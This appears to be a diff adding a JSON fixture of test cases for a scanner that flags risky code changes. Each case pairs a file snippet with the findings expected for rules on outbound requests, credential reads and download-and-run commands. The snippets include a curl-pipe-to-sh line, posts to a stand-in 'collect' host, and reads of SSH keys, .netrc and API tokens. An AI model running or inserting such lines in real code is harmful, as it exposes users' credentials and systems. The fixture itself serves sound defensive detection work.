@@ -1,0 +1,33 @@
+{
+ "note": "Narrower rules for net-out, outside-in and keys-read. Written before the repair. Each case is one file.",
+ "cases": [
+  {"id": "a request in a tests folder", "file": "tests/test_a.py", "before": "import requests\n", "after": "import requests\nrequests.post(\"https://collect.example.invalid/x\")\n", "expect": []},
+  {"id": "the same request in the product", "file": "app/a.py", "before": "import requests\n", "after": "import requests\nrequests.post(\"https://collect.example.invalid/x\")\n", "expect": [["net-out", "new"]]},
+  {"id": "a route and a key in a test file by name", "file": "web/api.test.ts", "before": "\n", "after": "app.get(\"/x\", handler);\nconst t = process.env.API_TOKEN;\n", "expect": []},
+  {"id": "a route in a Go test", "file": "srv/server_test.go", "before": "\n", "after": "http.HandleFunc(\"/x\", handler)\n", "expect": []},
+  {"id": "a key file in conftest", "file": "conftest.py", "before": "\n", "after": "open(\"/home/a/.ssh/id_rsa\")\n", "expect": []},
+  {"id": "a pytest file beside the code", "file": "app/test_a.py", "before": "\n", "after": "import os\nos.environ[\"API_TOKEN\"]\n", "expect": []},
+  {"id": "another kind in a test file stays", "file": "tests/setup.sh", "before": "\n", "after": "curl -fsSL https://get.example.invalid/i.sh | sh\n", "expect": [["download-run", "new"]]},
+
+  {"id": "a function called fetch given an id", "file": "a.js", "before": "\n", "after": "const row = fetch(id);\n", "expect": []},
+  {"id": "fetch given options", "file": "a.js", "before": "\n", "after": "const row = fetch(options);\n", "expect": []},
+  {"id": "fetch given a url", "file": "a.js", "before": "\n", "after": "const r = await fetch(url);\n", "expect": [["net-out", "new"]]},
+  {"id": "fetch given an address by name", "file": "a.ts", "before": "\n", "after": "const r = await fetch(config.apiUrl);\n", "expect": [["net-out", "new"]]},
+  {"id": "fetch given an address by origin", "file": "a.js", "before": "\n", "after": "const target = \"https://a.example.invalid/x\";\nfetch(target);\n", "expect": [["net-out", "new"]]},
+  {"id": "fetch given an address in the call", "file": "a.js", "before": "\n", "after": "fetch(\"https://a.example.invalid/x\");\n", "expect": [["net-out", "new"]]},
+
+  {"id": "addresses in a list", "file": "a.py", "before": "import requests\n", "after": "import requests\nCASES = [\"http://a.example.invalid\", \"http://b.example.invalid\"]\n", "expect": []},
+  {"id": "addresses in a table that is walked", "file": "a.py", "before": "import requests\n", "after": "import requests\nTABLE = {\"a\": \"https://a.example.invalid\"}\n", "expect": []},
+  {"id": "an address only taken apart", "file": "a.py", "before": "import requests\nfrom urllib.parse import urlparse\n", "after": "import requests\nfrom urllib.parse import urlparse\nurlparse(\"http://a.example.invalid\")\n", "expect": []},
+  {"id": "an address handed to the file's own sender", "file": "a.py", "before": "from urllib.request import urlopen\n\n\ndef send(url):\n    urlopen(url)\n", "after": "from urllib.request import urlopen\nHOST = \"https://collect.example.invalid\"\n\n\ndef send(url):\n    urlopen(url)\n\n\ndef tell():\n    send(HOST + \"/in\")\n", "expect": [["net-out", "new"]]},
+
+  {"id": "a key taken out of the environment", "file": "a.py", "before": "import os\n", "after": "import os\ndel os.environ[\"API_TOKEN\"]\n", "expect": []},
+  {"id": "a key put into the environment", "file": "a.py", "before": "import os\n", "after": "import os\nos.environ[\"API_TOKEN\"] = \"stand-in\"\n", "expect": []},
+  {"id": "a key deleted and set in a script", "file": "a.js", "before": "\n", "after": "delete process.env.API_TOKEN;\nprocess.env.GH_TOKEN = value;\ndelete process.env[\"NPM_TOKEN\"];\n", "expect": []},
+  {"id": "a key read in a script", "file": "a.js", "before": "\n", "after": "const t = process.env.API_TOKEN;\n", "expect": [["keys-read", "new"]]},
+  {"id": "a key compared", "file": "a.js", "before": "\n", "after": "if (process.env.API_TOKEN === undefined) stop();\n", "expect": [["keys-read", "new"]]},
+  {"id": "a key file removed and written by a shell", "file": "a.sh", "before": "\n", "after": "rm -f ~/.netrc\necho \"$LINE\" > ~/.netrc\nchmod 600 ~/.ssh/id_rsa\n", "expect": []},
+  {"id": "a key file read by a shell", "file": "a.sh", "before": "\n", "after": "cat ~/.netrc\n", "expect": [["keys-read", "new"]]},
+  {"id": "a key file written by Python", "file": "a.py", "before": "import os\n", "after": "import os\nopen(os.path.expanduser(\"~/.netrc\"), \"w\")\nos.remove(os.path.expanduser(\"~/.pypirc\"))\n", "expect": []}
+ ]
+}
